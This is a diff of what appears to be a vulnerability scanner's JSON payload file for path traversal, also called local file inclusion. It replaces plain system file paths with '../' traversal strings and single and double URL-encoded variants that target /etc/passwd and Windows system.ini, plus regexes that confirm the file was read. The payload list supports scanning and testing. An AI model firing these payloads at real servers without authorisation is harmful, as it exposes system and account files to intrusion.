@@ -4,85 +4,44 @@
             {
             "payload": [
                     "/etc/passwd",
-                    "/etc/apache2/apache2.conf",
-                    "/usr/local/etc/nginx/nginx.conf",
-                    "/etc/ssh/sshd_config",
-                    "/etc/bluetooth/input.conf",
-                    "/etc/bluetooth/main.conf",
-                    "/etc/bluetooth/network.conf",
-                    "/etc/cups/cupsd.conf",
-                    "/etc/adduser.conf",
-                    "/etc/ca-certificates.conf",
-                    "/etc/security/access.conf",
-                    "/etc/security/group.conf",
-                    "/etc/security/limits.conf",
-                    "/etc/security/namespace.conf",
-                    "/etc/security/pam_env.conf",
-                    "/etc/security/sepermit.conf",
-                    "/etc/ssh/sshd_config",
-                    "/etc/group",
-                    "/etc/group-",
-                    "/etc/passwd"
+                    "../../../../../../../../../etc/passwd",
+                    "..//..//..//..//..//..//..//..//..//etc//passwd",
+                    "%2Fetc%2Fpasswd",
+                    "%252Fetc%252Fpasswd",
+                    "%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%65%74%63%2f%70%61%73%73%77%64",
+                    "%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%2565%2574%2563%252f%2570%2561%2573%2573%2577%2564"
             ],
             "verify": [
-                        "# System-wide .bashrc file for interactive bash(1) shells.",
-                        "To enable the settings / commands in this file for login shells as well",
-                        "# Configuration file for the input service",
-                        "This section contains options which are not specific",
-                        "The HID Profile does not specify that devices must be bonded",
-                        "Defaults to true to maximize device compatibility.",
-                        "[General] # Defaults to",
-                        "Multiple Profiles Single Device (MPSD) configuration",
-                        "N = 0xXX Report advertisements every N x 100 msec (range: 0x01 to 0xFE) # 0xFF Report only one advertisement per device during monitoring period # Default: 0xFF #RSSISamplingPeriod=0xFF",
-                        "Do reverse service discovery for previously unknown devices that connect to",
-                        "# Configuration file for the network service",
-                        "# Configuration file for the CUPS scheduler",
-                        "# /etc/adduser.conf: `adduser' configuration",
-                        "# This file lists certificates that you wish to use or to ignore to be",
-                        "# Login access control table.",
-                        "# This is the configuration file for the pam_group module.",
-                        "# /etc/security/limits.conf",
-                        "# /etc/security/namespace.conf",
-                        "# This is the configuration file for pam_env, a PAM module to",
-                        "# /etc/security/sepermit.conf",
-                        "# This is the sshd server system-wide configuration file. See # sshd_config(5)",
-                        "([\\w]+:.*[0-9]: ?){2,}",
-                        "([\\w]+:.*[0-9]: ?\\w+:\\/\\w+:(\\/?\\w+\\/?)+){2,}"
+                    "root:x:0"
             ],
             "technologies": ["unix", "linux"],
             "type": "REGEX"
         },
-        {
-            "payload": ["/bin/ls", "/bin/cat", "/bin/mkdir", "/bin/rmdir", "/bin/cp", "/bin/ln", "/bin/mv", "/bin/chown", "/bin/chmod", "/bin/dd", "/bin/df", "/bin/tar", "/bin/less", "/bin/diff", "/bin/free", "/bin/tee", "/bin/truncate", "/bin/cut", "/bin/tr", "/bin/sort", "/bin/uniq", "/bin/head", "/bin/tail", "/bin/wc", "/bin/strings", "/usr/bin/ls", "/usr/bin/cat", "/usr/bin/mkdir", "/usr/bin/rmdir", "/usr/bin/cp", "/usr/bin/ln", "/usr/bin/mv", "/usr/bin/chown", "/usr/bin/chmod", "/usr/bin/dd", "/usr/bin/df", "/usr/bin/tar", "/usr/bin/less", "/usr/bin/diff", "/usr/bin/free", "/usr/bin/tee", "/usr/bin/truncate", "/usr/bin/cut", "/usr/bin/tr", "/usr/bin/sort", "/usr/bin/uniq", "/usr/bin/head", "/usr/bin/tail", "/usr/bin/wc", "/usr/bin/strings"],
-            "technologies": ["unix", "linux"],
-            "verify": [
-                "\\x7fELF\\x02\\x01\\x01"
-            ],
 
-            "type": "REGEX"
-        },
-            {
+        {
             "payload": [
-                    "C:\\Windows\\System32\\PING.EXE",
-                    "C:\\Windows\\System32\\ipconfig.exe",
-                    "C:\\Windows\\System32\\systeminfo.exe",
-                    "C:\\Windows\\System32\\shutdown.exe",
-                    "C:\\Windows\\System32\\tasklist.exe",
-                    "C:\\Windows\\System32\\diskpart.exe",
-                    "C:\\Windows\\System32\\net.exe"
+                    "C:\\Windows\\system.ini",
+                    "\\Windows\\system.ini",
+                    "C:/Windows/system.ini",
+                    "/Windows/system.ini",
+                    "%43%3a%2f%57%69%6e%64%6f%77%73%2f%73%79%73%74%65%6d%2e%69%6e%69",
+                    "%2f%57%69%6e%64%6f%77%73%2f%73%79%73%74%65%6d%2e%69%6e%69",
+                    "../../../../../../../../../Windows/system.ini",
+                    "%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%57%69%6e%64%6f%77%73%2f%73%79%73%74%65%6d%2e%69%6e%69",
+                    "..//..//..//..//..//..//..//..//..//Windows//system.ini",
+                    "%2e%2e%2f%2f%2e%2e%2f%2f%2e%2e%2f%2f%2e%2e%2f%2f%2e%2e%2f%2f%2e%2e%2f%2f%2e%2e%2f%2f%2e%2e%2f%2f%2e%2e%2f%2f%57%69%6e%64%6f%77%73%2f%2f%73%79%73%74%65%6d%2e%69%6e%69",
+                    "%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%2557%2569%256e%2564%256f%2577%2573%252f%2573%2579%2573%2574%2565%256d%252e%2569%256e%2569",
+                    "%252e%252e%252f%252f%252e%252e%252f%252f%252e%252e%252f%252f%252e%252e%252f%252f%252e%252e%252f%252f%252e%252e%252f%252f%252e%252e%252f%252f%252e%252e%252f%252f%252e%252e%252f%252f%2557%2569%256e%2564%256f%2577%2573%252f%252f%2573%2579%2573%2574%2565%256d%252e%2569%256e%2569",
+                    "..\\..\\..\\..\\..\\..\\..\\..\\..\\Windows\\system.ini",
+                    "..\\\\..\\\\..\\\\..\\\\..\\\\..\\\\..\\\\..\\\\..\\\\Windows\\\\system.ini",
+                    "%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%2e%2e%5c%57%69%6e%64%6f%77%73%5c%73%79%73%74%65%6d%2e%69%6e%69",
+                    "%2e%2e%5c%5c%2e%2e%5c%5c%2e%2e%5c%5c%2e%2e%5c%5c%2e%2e%5c%5c%2e%2e%5c%5c%2e%2e%5c%5c%2e%2e%5c%5c%2e%2e%5c%5c%57%69%6e%64%6f%77%73%5c%5c%73%79%73%74%65%6d%2e%69%6e%69",
+                    "%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%252e%252e%255c%2557%2569%256e%2564%256f%2577%2573%255c%2573%2579%2573%2574%2565%256d%252e%2569%256e%2569",
+                    "%252e%252e%255c%255c%252e%252e%255c%255c%252e%252e%255c%255c%252e%252e%255c%255c%252e%252e%255c%255c%252e%252e%255c%255c%252e%252e%255c%255c%252e%252e%255c%255c%252e%252e%255c%255c%2557%2569%256e%2564%256f%2577%2573%255c%255c%2573%2579%2573%2574%2565%256d%252e%2569%256e%2569"
+
                 ],
             "verify": [
-                "\\x50\\x45\\x00\\x00"
-            ],
-            "technologies": ["windows"],
-            "type": "REGEX"
-        },
-            {
-            "payload": [
-                    "C:\\Windows\\Logs\\CBS\\CBS.log"
-                ],
-            "verify": [
-                "(\\d\\d\\d\\d-\\d\\d?-\\d\\d? \\d\\d:\\d\\d:\\d\\d, Info\\W+CBS\\W+[\\w\\W]+\n){10,}"
+                "\\[boot\\]"
             ],
             "technologies": ["windows"],
             "type": "REGEX"
